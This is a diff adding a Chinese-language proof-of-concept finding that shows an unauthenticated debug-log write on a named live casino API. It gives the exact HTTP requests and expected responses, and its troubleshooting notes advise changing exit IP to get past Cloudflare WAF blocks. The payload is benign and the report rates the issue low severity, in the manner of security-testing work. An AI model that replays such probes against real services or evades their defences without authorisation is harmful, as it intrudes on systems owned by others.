@@ -1,0 +1,31 @@
+# api.crowncoinscasino.com POST /v2/debug/log 未授权日志写入（任意 title/message，204 接受）
+# finding_id=144 · task#30 · 2026-11-04 19:48 (Asia/Shanghai) 本机 macOS curl 直连（目标经 Cloudflare）
+# 前置条件：无需任何账号或 token
+#
+# ── 判据 1：不带 Authorization 发空 body，请求直达业务参数校验层（证明无认证/鉴权前置）──
+POST /v2/debug/log HTTP/2
+Host: api.crowncoinscasino.com
+User-Agent: Mozilla/5.0 ...
+Content-Type: application/json
+
+{}
+
+# 期望回显：HTTP/2 400
+# {"data":{},"errors":[{"name":"RequestInputValidationError","description":"Please check the request data","errorCode":3001,"fields":{"query":[],"params":[],"body":["data must have required property title","data must have required property message"]}}]}
+# 判读：返回 body 字段校验错误而非 401/403 ⇒ 写接口没有认证墙前置。
+#
+# ── 判据 2：未认证写入被接受 ──
+POST /v2/debug/log HTTP/2
+Host: api.crowncoinscasino.com
+Content-Type: application/json
+
+{"title":"probe","message":"benign-test-i3677"}
+
+# 期望回显：HTTP/2 204 No Content（无响应体），全程无 401/403 ⇒ 未授权日志写入/日志注入原语成立。
+#
+# 失败时常见原因：
+# · 返回 401/403：目标已补认证或 Cloudflare WAF/质询拦截（本条基于 2026-11-04 快照），换出口 IP 再判一次；
+# · 返回 400 但 errorCode/fields 不同：schema 变更，按提示补齐必填字段重试；
+# · 响应为 Cloudflare HTML 质询页：检查代理出口与 UA，必要时 --noproxy '*' 直连重发。
+#
+# 影响边界：仅构成未授权日志写入原语（severity=low）；下游管理端是否读取该日志、能否二次利用尚未验证。
